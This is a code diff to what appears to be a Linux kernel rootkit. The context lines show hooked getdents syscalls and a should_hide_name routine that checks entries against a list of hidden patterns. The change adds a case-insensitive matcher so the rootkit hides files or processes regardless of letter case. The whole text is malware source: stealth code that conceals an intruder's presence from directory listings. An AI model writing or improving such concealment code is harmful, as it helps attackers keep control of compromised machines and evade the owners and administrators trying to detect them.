@@ -18,6 +18,27 @@ static asmlinkage long (*orig_getdents64_ia32)(const struct pt_regs *);
 static asmlinkage long (*orig_getdents)(const struct pt_regs *);
 static asmlinkage long (*orig_getdents_ia32)(const struct pt_regs *);
 
+static notrace bool ci_contains(const char *haystack, const char *needle)
+{
+    const char *p;
+    size_t nl;
+
+    if (!haystack || !needle)
+        return false;
+    nl = strlen(needle);
+    if (nl == 0)
+        return true;
+    for (p = haystack; *p; p++) {
+        size_t i = 0;
+        while (i < nl && p[i] &&
+               tolower((unsigned char)p[i]) == tolower((unsigned char)needle[i]))
+            i++;
+        if (i == nl)
+            return true;
+    }
+    return false;
+}
+
 static notrace bool should_hide_name(const char *name)
 {
     int i, pid;
@@ -26,7 +47,7 @@ static notrace bool should_hide_name(const char *name)
         return false;
 
     for (i = 0; hidden_patterns[i] != NULL; i++) {
-        if (strstr(name, hidden_patterns[i]))
+        if (ci_contains(name, hidden_patterns[i]))
             return true;
     }
 
